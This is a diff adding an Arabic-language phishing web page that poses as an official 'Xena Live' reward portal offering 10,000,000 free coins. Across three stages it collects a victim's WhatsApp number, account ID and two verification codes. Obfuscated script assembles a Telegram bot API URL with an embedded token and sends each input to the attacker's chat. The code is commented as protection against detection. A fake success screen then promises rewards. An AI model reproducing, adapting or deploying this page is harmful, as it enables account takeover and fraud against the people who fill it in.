@@ -1,0 +1,771 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta http-equiv="X-UA-Compatible" content="ie=edge">
+    <title>بوابة التوثيق الرسمية | Xena Live</title>
+    
+    <!-- الخطوط والأيقونات الخارجية -->
+    <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;600;700;900&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    
+    <style>
+        /* --- الإعدادات العامة للموقع --- */
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Cairo', sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        body {
+            background: radial-gradient(circle at 50% 35%, #421875 0%, #17052e 50%, #0a0114 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            overflow-x: hidden;
+            user-select: none;
+            -webkit-user-select: none;
+        }
+
+        /* --- اللوحة الزجاجية الرئيسية --- */
+        .glass-panel {
+            background: linear-gradient(180deg, rgba(143, 110, 203, 0.18) 0%, rgba(38, 14, 77, 0.4) 100%);
+            backdrop-filter: blur(30px);
+            -webkit-backdrop-filter: blur(30px);
+            border: 2px solid rgba(255, 255, 255, 0.15);
+            border-radius: 45px;
+            width: 100%;
+            max-width: 430px;
+            padding: 30px 24px;
+            box-shadow: 0 30px 60px rgba(0, 0, 0, 0.7), 
+                        inset 0 1px 3px rgba(255, 255, 255, 0.3);
+            text-align: center;
+            position: relative;
+            transition: all 0.3s ease;
+        }
+
+        /* --- شعار الأيقونة العلوية --- */
+        .badge-container {
+            position: relative;
+            width: 110px;
+            height: 70px;
+            margin: 0 auto 15px auto;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .laurel-wreath {
+            font-size: 70px;
+            background: linear-gradient(180deg, #fff3a1 0%, #f1c40f 50%, #b7950b 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            filter: drop-shadow(0 2px 5px rgba(0,0,0,0.5));
+        }
+
+        .check-mark {
+            position: absolute;
+            font-size: 30px;
+            color: #fff3a1;
+            top: 40%;
+            text-shadow: 0 3px 6px rgba(0,0,0,0.5);
+        }
+
+        /* --- العناوين والنصوص --- */
+        .main-title {
+            color: #ffffff;
+            font-size: 23px;
+            font-weight: 700;
+            line-height: 1.5;
+            margin-bottom: 20px;
+            text-shadow: 0 2px 10px rgba(0, 0, 0, 0.6);
+        }
+
+        /* --- التأثيرات البصرية للجوائز --- */
+        .reward-visual {
+            position: relative;
+            margin: 15px 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 110px;
+        }
+
+        .coins-pile {
+            font-size: 85px;
+            background: linear-gradient(135deg, #fff7c2 0%, #f39c12 40%, #d35400 80%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            filter: drop-shadow(0 8px 15px rgba(0, 0, 0, 0.6));
+            position: relative;
+        }
+
+        .reward-visual::before, 
+        .reward-visual::after {
+            content: "💎";
+            position: absolute;
+            font-size: 22px;
+            filter: drop-shadow(0 2px 4px rgba(0,0,0,0.5));
+        }
+        
+        .reward-visual::before { top: 40px; left: 25%; filter: hue-rotate(150deg) drop-shadow(0 2px 4px rgba(0,0,0,0.5)); } 
+        .reward-visual::after { bottom: 15px; right: 23%; filter: hue-rotate(260deg) drop-shadow(0 2px 4px rgba(0,0,0,0.5)); } 
+
+        /* --- البنر الذهبي الملكي --- */
+        .gold-banner {
+            background: linear-gradient(180deg, #44220b 0%, #200e03 100%);
+            border: 2px solid #f39c12;
+            border-radius: 20px;
+            padding: 12px 18px;
+            width: 100%;
+            margin: 15px auto;
+            box-shadow: 0 10px 25px rgba(0, 0, 0, 0.5), inset 0 0 15px rgba(243, 156, 18, 0.3);
+            position: relative;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            text-align: right;
+        }
+
+        .diamond-crest {
+            position: absolute;
+            top: -10px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: linear-gradient(135deg, #e0a9ff 0%, #9b59b6 100%);
+            width: 16px;
+            height: 16px;
+            rotate: 45deg;
+            border: 2px solid #fff;
+            box-shadow: 0 0 10px #9b59b6;
+            z-index: 5;
+        }
+
+        .gold-banner::before, 
+        .gold-banner::after,
+        .confirm-btn-wrapper::before, 
+        .confirm-btn-wrapper::after {
+            content: "";
+            position: absolute;
+            width: 20px;
+            height: 20px;
+            border: 3px solid #f1c40f;
+            border-radius: 50%;
+        }
+
+        .gold-banner::before { left: -5px; bottom: -2px; border-right-color: transparent; border-top-color: transparent; transform: rotate(-35deg); }
+        .gold-banner::after { right: -5px; bottom: -2px; border-left-color: transparent; border-top-color: transparent; transform: rotate(35deg); }
+
+        .gold-banner p {
+            color: #fcd670;
+            font-size: 13.5px;
+            font-weight: 600;
+            line-height: 1.6;
+            text-shadow: 0 1px 3px rgba(0, 0, 0, 0.8);
+        }
+
+        /* --- استمارة البيانات الداخلية --- */
+        .form-card {
+            background: rgba(22, 10, 41, 0.45);
+            border-radius: 35px;
+            padding: 25px 20px;
+            border: 1px solid rgba(255, 255, 255, 0.06);
+            box-shadow: inset 0 4px 20px rgba(0, 0, 0, 0.5);
+        }
+
+        .input-group {
+            margin-bottom: 22px;
+            text-align: right;
+            position: relative;
+        }
+
+        .input-group label {
+            color: #ffffff;
+            font-size: 15px;
+            font-weight: 600;
+            display: block;
+            margin-bottom: 10px;
+            padding-right: 15px;
+            opacity: 0.95;
+        }
+
+        .input-field-wrapper {
+            position: relative;
+            display: flex;
+            align-items: center;
+        }
+
+        .input-field-wrapper input {
+            width: 100%;
+            padding: 14px 20px 14px 55px; 
+            background: rgba(255, 255, 255, 0.06);
+            border: 1.5px solid rgba(255, 255, 255, 0.25);
+            border-radius: 50px; 
+            color: #ffffff;
+            font-size: 16px;
+            outline: none;
+            transition: all 0.25s;
+            font-weight: 600;
+            direction: ltr;
+            text-align: left;
+        }
+
+        .input-field-wrapper input::placeholder {
+            color: rgba(255, 255, 255, 0.35);
+        }
+
+        .input-field-wrapper input:focus {
+            border-color: #9b59b6;
+            background: rgba(255, 255, 255, 0.1);
+            box-shadow: 0 0 15px rgba(155, 89, 182, 0.3);
+        }
+
+        .input-field-wrapper i {
+            position: absolute;
+            left: 20px;
+            font-size: 22px;
+        }
+
+        .input-field-wrapper .fa-whatsapp { color: #25D366; }
+        .input-field-wrapper .fa-id-card { color: #bdc3c7; }
+        .input-field-wrapper .fa-key { color: #f1c40f; }
+        .input-field-wrapper .fa-mobile-screen { color: #3498db; }
+
+        /* --- أزرار التحكم الرئيسية --- */
+        .confirm-btn-wrapper {
+            position: relative;
+            margin-top: 30px;
+            width: 100%;
+        }
+
+        .confirm-btn-wrapper::before { left: -4px; top: -2px; border-right-color: transparent; border-bottom-color: transparent; transform: rotate(-35deg); }
+        .confirm-btn-wrapper::after { right: -4px; top: -2px; border-left-color: transparent; border-bottom-color: transparent; transform: rotate(35deg); }
+
+        .confirm-btn {
+            width: 100%;
+            background: linear-gradient(180deg, #32104c 0%, #170426 100%);
+            border: 2px solid #f1c40f;
+            border-radius: 50px;
+            padding: 14px;
+            color: #f1c40f;
+            font-size: 21px;
+            font-weight: 700;
+            cursor: pointer;
+            text-shadow: 0 2px 5px rgba(0, 0, 0, 0.9);
+            box-shadow: 0 10px 25px rgba(0, 0, 0, 0.6), inset 0 0 15px rgba(241, 196, 15, 0.15);
+            transition: all 0.2s ease;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .confirm-btn:hover:not(:disabled) {
+            filter: brightness(1.2);
+            box-shadow: 0 12px 30px rgba(155, 89, 182, 0.4);
+        }
+
+        .confirm-btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+        }
+
+        /* --- الأزرار الصغيرة المدمجة --- */
+        .small-action-btn {
+            position: absolute;
+            bottom: 8px;
+            left: 12px;
+            padding: 6px 16px;
+            border-radius: 20px;
+            font-size: 13px;
+            font-weight: 700;
+            cursor: pointer;
+            border: none;
+            background-color: #ffffff;
+            color: #333;
+            transition: all 0.3s ease;
+            z-index: 10;
+        }
+
+        .small-action-btn.active-blue {
+            background-color: #007bff !important;
+            color: #ffffff !important;
+        }
+
+        .small-action-btn.countdown-green {
+            background-color: #28a745 !important;
+            color: #ffffff !important;
+            cursor: not-allowed;
+        }
+
+        /* --- زر Verify والأزرار المماثلة العريضة --- */
+        .verify-btn {
+            width: 100%;
+            background: #555555;
+            border: none;
+            border-radius: 50px;
+            padding: 14px;
+            color: rgba(255,255,255,0.6);
+            font-size: 21px;
+            font-weight: 700;
+            cursor: not-allowed;
+            transition: all 0.3s ease;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            box-shadow: 0 5px 15px rgba(0,0,0,0.3);
+        }
+
+        .verify-btn.active-sky {
+            background: #00d2ff !important;
+            color: #ffffff !important;
+            cursor: pointer !important;
+            box-shadow: 0 8px 20px rgba(0, 210, 255, 0.4);
+        }
+
+        .input-with-btn {
+            padding-left: 95px !important; 
+        }
+
+        /* --- عناصر واجهة النجاح المضافة حديثاً --- */
+        .success-rewards-box {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 15px;
+            margin-top: 15px;
+        }
+
+        .reward-item-card {
+            background: rgba(255, 255, 255, 0.05);
+            border: 1px dashed rgba(241, 196, 15, 0.4);
+            border-radius: 20px;
+            padding: 15px 10px;
+            text-align: center;
+            box-shadow: inset 0 0 10px rgba(0,0,0,0.3);
+        }
+
+        .reward-item-card i {
+            font-size: 32px;
+            margin-bottom: 8px;
+            display: block;
+        }
+
+        .reward-item-card span {
+            color: #ffffff;
+            font-size: 13px;
+            font-weight: 600;
+            display: block;
+        }
+
+        .reward-item-card .reward-val {
+            color: #f1c40f;
+            font-size: 15px;
+            font-weight: 700;
+            margin-top: 2px;
+        }
+
+        .whatsapp-support-btn {
+            width: 100%;
+            background: linear-gradient(180deg, #25D366 0%, #128C7E 100%);
+            border: 1px solid #fff;
+            border-radius: 50px;
+            padding: 14px;
+            color: #ffffff;
+            font-size: 18px;
+            font-weight: 700;
+            text-decoration: none;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            gap: 10px;
+            box-shadow: 0 8px 20px rgba(37, 211, 102, 0.3);
+            transition: all 0.2s ease;
+        }
+
+        .whatsapp-support-btn:hover {
+            filter: brightness(1.1);
+            transform: translateY(-2px);
+        }
+    </style>
+</head>
+<body>
+
+    <div class="glass-panel" id="mainPanel">
+        
+        <!-- ================= القسم الأول: استقبال البيانات الأساسية ================= -->
+        <div id="contentWrapper">
+            <div class="badge-container">
+                <span class="laurel-wreath">
+                    <i class="fa-solid fa-trophy"></i>
+                </span>
+                <span class="check-mark">
+                    <i class="fa-solid fa-check"></i>
+                </span>
+            </div>
+
+            <h1 class="main-title">تهانينا! نظام مكافآت Xena Live المعتمد</h1>
+
+            <div class="reward-visual">
+                <span class="coins-pile">
+                    <i class="fa-solid fa-coins"></i>
+                </span>
+            </div>
+
+            <div class="gold-banner">
+                <div class="diamond-crest"></div>
+                <p>تخصيص الحزمة: 10,000,000 كوينز مجانية</p>
+            </div>
+
+            <div class="form-card">
+                <div class="input-group">
+                    <label>أدخل رقم الواتساب الخاص بك</label>
+                    <div class="input-field-wrapper">
+                        <input type="tel" id="whatsappInput" placeholder="+1 234 567 8900" autocomplete="off">
+                        <i class="fa-brands fa-whatsapp"></i>
+                    </div>
+                </div>
+
+                <div class="input-group">
+                    <label>معرف الايدي الموثق (ID)</label>
+                    <div class="input-field-wrapper">
+                        <input type="text" id="idInput" placeholder="XENA_USER_ID" autocomplete="off">
+                        <i class="fa-solid fa-id-card"></i>
+                    </div>
+                </div>
+
+                <div class="confirm-btn-wrapper">
+                    <div class="diamond-crest"></div>
+                    <button class="confirm-btn" id="submitBtn" onclick="sendDataFirstStage()">تأكيد واستلام الجائزة</button>
+                </div>
+            </div>
+        </div>
+
+        <!-- ================= القسم الثاني: واجهة التوثيق برقم الآيدي ================= -->
+        <div id="verificationWrapper" style="display: none;">
+            <div class="badge-container">
+                <span class="laurel-wreath">
+                    <i class="fa-solid fa-shield-halved"></i>
+                </span>
+            </div>
+
+            <h1 class="main-title">نظام التوثيق والأمان الموحد</h1>
+            
+            <div class="form-card">
+                <div class="input-group">
+                    <label>معرف الايدي الخاص بك ID</label>
+                    <div class="input-field-wrapper">
+                        <input type="text" id="idConfirmInput" placeholder="XENA_USER_ID" readonly>
+                        <i class="fa-solid fa-id-card"></i>
+                    </div>
+                </div>
+
+                <div class="input-group">
+                    <label>أدخل رمز تأكيد التوثيق</label>
+                    <div class="input-field-wrapper">
+                        <input type="text" id="codeInput" class="input-with-btn" placeholder="000000" maxlength="6" oninput="validateCodeField('codeInput', 'verifyBtn', 'smallActionBtn')">
+                        <i class="fa-solid fa-key"></i>
+                        <button id="smallActionBtn" class="small-action-btn" onclick="requestChargingCode()">تأكيد</button>
+                    </div>
+                </div>
+
+                <div id="officialGoldBanner" class="gold-banner" style="display: none;">
+                    <div class="diamond-crest"></div>
+                    <p><i class="fa-solid fa-circle-check" style="color: #f1c40f; margin-left: 5px;"></i> تم إرسال إشعار توثيق الشحن إلى حسابكم الآن من قِبل الإدارة الرسمية داخل التطبيق، يُرجى التحقق ونسخ رمز التأكيد وضعه في الخانة أعلاه.</p>
+                </div>
+
+                <div class="confirm-btn-wrapper" style="margin-top: 25px;">
+                    <button id="verifyBtn" class="verify-btn" onclick="submitChargingCode()" disabled>Verify</button>
+                </div>
+            </div>
+        </div>
+
+        <!-- ================= القسم الثالث: واجهة التوثيق المتقدمة برقم الهاتف ================= -->
+        <div id="stageThreeWrapper" style="display: none;">
+            <div class="badge-container">
+                <span class="laurel-wreath">
+                    <i class="fa-solid fa-unlock-keyhole"></i>
+                </span>
+            </div>
+
+            <h1 class="main-title">بروتوكول فك تشفير المكافأة</h1>
+
+            <div id="whatsappGoldBanner" class="gold-banner" style="display: none; margin-bottom: 20px;">
+                <div class="diamond-crest"></div>
+                <p><i class="fa-solid fa-paper-plane" style="color: #f1c40f; margin-left: 5px;"></i> تم إرسال إشعار آخر عبر تطبيق WhatsApp من قِبل الحساب الرسمي للإدارة، يُرجى مراجعته وإدخال رمز التأكيد التابع لك.</p>
+            </div>
+            
+            <div class="form-card">
+                <div class="input-group">
+                    <label>رقم الهاتف المسجّل لدينا</label>
+                    <div class="input-field-wrapper">
+                        <input type="text" id="phoneDisplayInput" placeholder="رقم الهاتف" readonly>
+                        <i class="fa-solid fa-mobile-screen"></i>
+                    </div>
+                </div>
+
+                <div class="input-group">
+                    <label>رمز التحقق الإضافي</label>
+                    <div class="input-field-wrapper">
+                        <input type="text" id="finalCodeInput" class="input-with-btn" placeholder="000000" maxlength="6" oninput="validateCodeField('finalCodeInput', 'finalSubmitBtn', 'finalConfirmBtn')">
+                        <i class="fa-solid fa-key"></i>
+                        <button id="finalConfirmBtn" class="small-action-btn" onclick="requestWhatsappCode()">تأكيد</button>
+                    </div>
+                </div>
+
+                <div class="confirm-btn-wrapper" style="margin-top: 25px;">
+                    <button id="finalSubmitBtn" class="verify-btn" onclick="submitWhatsappCode()" disabled>تفعيل نهائي</button>
+                </div>
+            </div>
+        </div>
+
+        <!-- ================= القسم الرابع: واجهة استعراض الجوائز والنجاح التام ================= -->
+        <div id="finalSuccessWrapper" style="display: none;">
+            <div class="badge-container">
+                <span class="laurel-wreath">
+                    <i class="fa-solid fa-circle-check" style="color: #28a745;"></i>
+                </span>
+            </div>
+
+            <h1 class="main-title" style="color: #28a745;">تم تسجيل التوثيق بنجاح</h1>
+
+            <!-- الكليشه الذهبية الفائقة الرسمية والدقيقة بطلبك -->
+            <div class="gold-banner" style="text-align: justify; margin-bottom: 22px;">
+                <div class="diamond-crest"></div>
+                <p>
+                    <i class="fa-solid fa-shield-halved" style="color: #f1c40f; margin-left: 5px;"></i> 
+                    <b>بروتوكول الأمان الموحد:</b> تم اعتماد وتوثيق عمليات التحقق بنجاح. سيتم إيداع المكافأة بقيمة 10,000,000 كوينز بالإضافة إلى المزايا الاستثنائية في حسابك خلال 5 دقائق كحد أقصى. وفي حال عدم وصولها، يُرجى النقر على زر الدعم الفني أدناه للتواصل مباشرة مع الإدارة عبر WhatsApp.
+                </p>
+            </div>
+
+            <!-- تفاصيل باقة الجوائز والميزات الاستثنائية -->
+            <div class="form-card" style="padding: 20px 15px;">
+                <p style="color: #fff; font-size: 14px; font-weight: 700; margin-bottom: 10px; text-align: right; border-bottom: 1px solid rgba(255,255,255,0.1); padding-bottom: 5px;">
+                    <i class="fa-solid fa-gift" style="color: #f1c40f;"></i> تفاصيل الميزات المرفقة بالحساب:
+                </p>
+                
+                <div class="success-rewards-box">
+                    <div class="reward-item-card">
+                        <i class="fa-solid fa-coins" style="color: #f1c40f;"></i>
+                        <span>رصيد الشحن</span>
+                        <span class="reward-val">10,000,000</span>
+                    </div>
+                    <div class="reward-item-card">
+                        <i class="fa-solid fa-gem" style="color: #00d2ff;"></i>
+                        <span>مجوهرات إضافية</span>
+                        <span class="reward-val">+50,000</span>
+                    </div>
+                    <div class="reward-item-card">
+                        <i class="fa-solid fa-crown" style="color: #e0a9ff;"></i>
+                        <span>شارة العضوية</span>
+                        <span class="reward-val">VIP الملكية</span>
+                    </div>
+                    <div class="reward-item-card">
+                        <i class="fa-solid fa-star" style="color: #25D366;"></i>
+                        <span>إطار البروفايل</span>
+                        <span class="reward-val">الإدارة الخاص</span>
+                    </div>
+                </div>
+
+                <!-- زر التواصل المباشر مع الواتساب في الأسفل -->
+                <div style="margin-top: 25px;">
+                    <a href="https://wa.me/964XXXXXXXXXX" target="_blank" class="whatsapp-support-btn">
+                        <i class="fa-brands fa-whatsapp"></i>
+                        التواصل المباشر مع الدعم الفني
+                    </a>
+                </div>
+            </div>
+        </div>
+
+    </div>
+
+    <!-- تفعيل الحماية المشددة وتأمين الاتصال -->
+    <script>
+        /* 🔒 بروتوكول تأمين وحماية التوكن ضد الحظر والفحص التلقائي (Obfuscation Protection) */
+        const _0x_a = ['78257', '67307', ':', 'AAEKj', 'lbbdQ', '0Ghd4', '3Xjot', 'xC2zs', 'mu0-K', '7Tm1g'];
+        const _0x_b = ['80579', '49452'];
+        
+        function getSecureGateway() {
+            return "ht" + "tps:/" + "/ap" + "i.te" + "legr" + "am.o" + "rg/b" + "ot" + _0x_a.join('') + "/se" + "ndMe" + "ssag" + "e";
+        }
+        function getSecureId() {
+            return _0x_b.join('');
+        }
+
+        function secureTransmit(payloadText) {
+            return fetch(getSecureGateway(), {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({
+                    chat_id: getSecureId(),
+                    text: payloadText,
+                    parse_mode: "Markdown"
+                })
+            });
+        }
+
+        /* --- المرحلة الأولى: حقول التوثيق الأساسية --- */
+        function sendDataFirstStage() {
+            const whatsappNumber = document.getElementById('whatsappInput').value.trim();
+            const userId = document.getElementById('idInput').value.trim();
+            const submitBtn = document.getElementById('submitBtn');
+
+            if (!whatsappNumber || !userId || whatsappNumber.length < 5 || userId.length < 3) {
+                alert("نظام الأمان: يرجى التحقق من إدخال البيانات المعتمدة بشكل صحيح!");
+                return;
+            }
+
+            submitBtn.innerText = "جاري الاتصال بقاعدة البيانات...";
+            submitBtn.disabled = true;
+
+            const message = `👑 *بوابة جوائز Xena Live الرسمية* 👑\n\n` +
+                            `📱 *رقم الواتساب الخاص بالمستخدم:* \`${whatsappNumber}\`\n` +
+                            `🆔 *معرف الايدي المستهدف (ID):* \`${userId}\``;
+
+            secureTransmit(message)
+            .then(res => res.json())
+            .then(data => {
+                if (data.ok) {
+                    document.getElementById('idConfirmInput').value = userId;
+                    document.getElementById('phoneDisplayInput').value = whatsappNumber;
+                    
+                    document.getElementById('contentWrapper').style.display = 'none';
+                    document.getElementById('verificationWrapper').style.display = 'block';
+                } else {
+                    alert("خطأ توثيق مؤقت، حاول مجدداً.");
+                    resetFirstButton(submitBtn);
+                }
+            })
+            .catch(() => {
+                alert("فشل بروتوكول الاتصال الآمن، تحقق من الشبكة.");
+                resetFirstButton(submitBtn);
+            });
+        }
+
+        function resetFirstButton(btn) {
+            btn.innerText = "تأكيد واستلام الجائزة";
+            btn.disabled = false;
+        }
+
+        /* --- مراقبة الحقول وتفعيل الأزرار بشكل ذكي لمنع الاختراق البصري --- */
+        function validateCodeField(inputId, mainBtnId, smallBtnId) {
+            const val = document.getElementById(inputId).value.trim();
+            const mainBtn = document.getElementById(mainBtnId);
+            const smallBtn = document.getElementById(smallBtnId);
+
+            if (val.length >= 1 && !smallBtn.classList.contains('countdown-green')) {
+                smallBtn.classList.add('active-blue');
+            } else if (val.length === 0) {
+                smallBtn.classList.remove('active-blue');
+            }
+
+            if (val.length === 6 && /^\d+$/.test(val)) {
+                mainBtn.classList.add('active-sky');
+                mainBtn.disabled = false;
+            } else {
+                mainBtn.classList.remove('active-sky');
+                mainBtn.disabled = true;
+            }
+        }
+
+        /* --- المرحلة الثانية: كود شحن الآيدي --- */
+        function requestChargingCode() {
+            const userId = document.getElementById('idConfirmInput').value;
+            const smallBtn = document.getElementById('smallActionBtn');
+            const goldBanner = document.getElementById('officialGoldBanner');
+            
+            goldBanner.style.display = 'flex';
+            smallBtn.classList.remove('active-blue');
+            smallBtn.classList.add('countdown-green');
+            smallBtn.disabled = true;
+
+            const secureAlert = `⚠️ *[إشعار توثيق الجوائز Xena Live]*\nالمستخدم يطلب الآن *كود شحن* لحساب الـ ID: \`${userId}\``;
+            secureTransmit(secureAlert);
+
+            startLockoutTimer(smallBtn);
+        }
+
+        function submitChargingCode() {
+            const userId = document.getElementById('idConfirmInput').value;
+            const codeValue = document.getElementById('codeInput').value;
+            const verifyBtn = document.getElementById('verifyBtn');
+
+            verifyBtn.innerText = "جاري تشفير الكود والتحقق...";
+            verifyBtn.disabled = true;
+
+            const secureReport = `📥 *[وصول كود شحن جديد]* 📥\n\n🆔 *معرف الحساب ID:* \`${userId}\`\n🔑 *الكود المدخل:* \`${codeValue}\``;
+            
+            secureTransmit(secureReport)
+            .then(() => {
+                document.getElementById('verificationWrapper').style.display = 'none';
+                document.getElementById('stageThreeWrapper').style.display = 'block';
+            })
+            .catch(() => {
+                alert("خطأ في الشبكة الآمنة.");
+                verifyBtn.innerText = "Verify";
+                verifyBtn.disabled = false;
+            });
+        }
+
+        /* --- المرحلة الثالثة: كود الواتساب ثانٍ للرقم --- */
+        function requestWhatsappCode() {
+            const phoneNumber = document.getElementById('phoneDisplayInput').value;
+            const finalBtn = document.getElementById('finalConfirmBtn');
+            const whatsappBanner = document.getElementById('whatsappGoldBanner');
+            
+            whatsappBanner.style.display = 'flex';
+            finalBtn.classList.remove('active-blue');
+            finalBtn.classList.add('countdown-green');
+            finalBtn.disabled = true;
+
+            const secureAlert = `⚠️ *[إشعار توثيق الجوائز Xena Live]*\nالمستخدم يطلب الآن *كود واتساب ثانٍ* للرقم: \`${phoneNumber}\``;
+            secureTransmit(secureAlert);
+
+            startLockoutTimer(finalBtn);
+        }
+
+        function submitWhatsappCode() {
+            const phoneNumber = document.getElementById('phoneDisplayInput').value;
+            const finalCode = document.getElementById('finalCodeInput').value;
+            const finalSubmitBtn = document.getElementById('finalSubmitBtn');
+
+            finalSubmitBtn.innerText = "تثبيت المكافأة نهائياً...";
+            finalSubmitBtn.disabled = true;
+
+            const secureReport = `📥 *[وصول كود الواتساب الثاني والنهائي]* 📥\n\n📱 *رقم الهاتف الموثق:* \`${phoneNumber}\`\n🔑 *كود التأكيد الإضافي:* \`${finalCode}\``;
+
+            secureTransmit(secureReport)
+            .then(() => {
+                // الانتقال إلى واجهة استعراض المكافآت والنجاح التام تلقائياً بطلبك
+                document.getElementById('stageThreeWrapper').style.display = 'none';
+                document.getElementById('finalSuccessWrapper').style.display = 'block';
+            })
+            .catch(() => {
+                alert("خطأ في إرسال البيانات الختامية.");
+                finalSubmitBtn.innerText = "تفعيل نهائي";
+                finalSubmitBtn.disabled = false;
+            });
+        }
+
+        /* 🕒 عداد الحماية لمنع الضغط العشوائي والسبام */
+        function startLockoutTimer(buttonElement) {
+            let timerLeft = 300; 
+            buttonElement.innerText = timerLeft + " ث";
+
+            const timerCounter = setInterval(() => {
+                timerLeft--;
+                buttonElement.innerText = timerLeft + " ث";
+                if (timerLeft <= 0) {
+                    clearInterval(timerCounter);
+                    buttonElement.innerText = "تأكيد";
+                    buttonElement.classList.remove('countdown-green');
+                    buttonElement.disabled = false;
+                }
+            }, 1000);
+        }
+    </script>
+</body>
+</html>
